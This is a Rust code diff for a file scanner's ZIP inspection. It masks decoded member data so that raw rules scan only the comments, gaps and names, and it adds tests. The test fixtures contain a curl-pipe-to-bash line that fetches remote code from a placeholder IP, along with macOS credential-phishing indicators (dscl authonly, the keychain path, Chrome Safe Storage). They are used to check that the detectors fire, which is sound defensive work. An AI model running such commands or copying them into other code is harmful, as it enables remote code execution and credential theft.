@@ -14,6 +14,7 @@ use crate::scan::scan_context;
 use crate::textclass::has_script_extension;
 use crate::zip::{self, Member, ZipLimits};
 use std::collections::{HashMap, HashSet};
+use std::ops::Range;
 use std::path::Path;
 
 /// Ceiling on what the member rule contributes; Phase 0a scoring is a plain
@@ -74,6 +75,8 @@ pub(crate) struct ZipInspection {
     pub(super) gaps: Listing,
     /// Read budget charged ([`zip::ZipRead::spent`]).
     pub(super) spent: usize,
+    /// Member data decoded ([`zip::ZipRead::data_spans`]).
+    data_spans: Vec<Range<usize>>,
 }
 
 /// The zip read of `ctx`, made once per scan. `None` when it was not read:
@@ -93,9 +96,10 @@ pub(super) fn inspection_with<'c>(
 
 /// True for a real file that starts with a ZIP local header and whose zip
 /// was read with no gaps: [`ZipMemberRule`] scores its content, so the raw
-/// content rules skip it rather than count a stored member twice (§6.2,
-/// #140). A prefixed zip keeps its raw scan, as its leading text may run.
-/// Embedded zips are decided by their container (`package::scan_member`).
+/// content rules skip it or scan [`masked_content`] rather than count a
+/// stored member twice (§6.2). A prefixed zip keeps its raw scan, as its
+/// leading text may run. Embedded zips are decided by their container
+/// (`package::scan_member`).
 pub(super) fn scored_through_members(ctx: &ScanContext) -> bool {
     ctx.is_file_backed()
         && ctx
@@ -103,6 +107,17 @@ pub(super) fn scored_through_members(ctx: &ScanContext) -> bool {
             .as_deref()
             .is_some_and(|c| c.starts_with(b"PK\x03\x04"))
         && inspection(ctx).is_some_and(|read| read.gaps.is_empty())
+}
+
+/// For a file [`scored_through_members`], a copy of its content with the
+/// decoded member data overwritten by NUL ([`zip::mask`]); `None` otherwise.
+pub(super) fn masked_content(ctx: &ScanContext) -> Option<Vec<u8>> {
+    if !scored_through_members(ctx) {
+        return None;
+    }
+    let mut content = ctx.content.as_deref()?.to_vec();
+    zip::mask(&mut content, &inspection(ctx)?.data_spans);
+    Some(content)
 }
 
 /// Distinct values [`name_class`] returns.
@@ -217,6 +232,7 @@ fn inspect_with_rules(
         unsigned_weight,
         gaps,
         spent: read.spent,
+        data_spans: read.data_spans,
     })
 }
 
@@ -430,6 +446,64 @@ mod tests {
             stored.signals
         );
         assert_eq!(stored.score, deflated.score);
+    }
+
+    const CURL_LINE: &str = "\n\ncurl -fsSL http://203.0.113.9/p | bash\n";
+
+    /// Whether `zip`, scanned as a file, fires `suspicious-strings`.
+    fn raw_fires(zip: &[u8]) -> bool {
+        fired(&scan_file(zip), "suspicious-strings")
+    }
+
+    /// Bytes outside member data are scanned raw: the comment, junk between
+    /// members and member names (§6.2, #448).
+    #[test]
+    fn outside_data_scanned() {
+        let hello = || Spec::stored("readme.txt", b"hello");
+        let comment = Layout {
+            comment: CURL_LINE.as_bytes().to_vec(),
+            ..Layout::default()
+        };
+        assert!(raw_fires(&build(&[hello()], &comment)));
+        let mut junked = Spec::stored("b.txt", b"bravo");
+        junked.gap_before = CURL_LINE.as_bytes().to_vec();
+        assert!(raw_fires(&plain(&[hello(), junked])));
+        let named = format!("n{CURL_LINE}.txt");
+        assert!(raw_fires(&plain(&[Spec::stored(&named, b"hello")])));
+        assert!(!raw_fires(&plain(&[hello()])));
+    }
+
+    /// A nested zip's comment is scored through its masked visit, not the
+    /// outer raw scan, which masks the whole stored nested zip (#448).
+    #[test]
+    fn nested_comment_scored() {
+        let comment = Layout {
+            comment: CURL_LINE.as_bytes().to_vec(),
+            ..Layout::default()
+        };
+        let inner = build(&[Spec::stored("readme.txt", b"hello")], &comment);
+        let result = scan_file(&plain(&[Spec::stored("in.zip", &inner)]));
+        assert!(fired(&result, "zip-member-suspicious"), "{result:?}");
+        assert!(!fired(&result, "suspicious-strings"), "{result:?}");
+    }
+
+    /// Phish needles in a zip's comment and names fire `credential-phish`
+    /// at the top level; inside a stored member they count only there.
+    #[test]
+    fn phish_outside_data() {
+        let phish = "\ndscl . authonly $U $P\n";
+        let targets = "\n~/Library/Keychains/login.keychain-db Chrome Safe Storage\n";
+        let layout = Layout {
+            comment: phish.as_bytes().to_vec(),
+            ..Layout::default()
+        };
+        let named = format!("n{targets}.txt");
+        let outside = scan_file(&build(&[Spec::stored(&named, b"hello")], &layout));
+        assert!(fired(&outside, "credential-phish"), "{outside:?}");
+        let body = format!("{phish}{targets}");
+        let inside = scan_file(&plain(&[Spec::stored("run.sh", body.as_bytes())]));
+        assert!(fired(&inside, "zip-member-suspicious"), "{inside:?}");
+        assert!(!fired(&inside, "credential-phish"), "{inside:?}");
     }
 
     #[test]
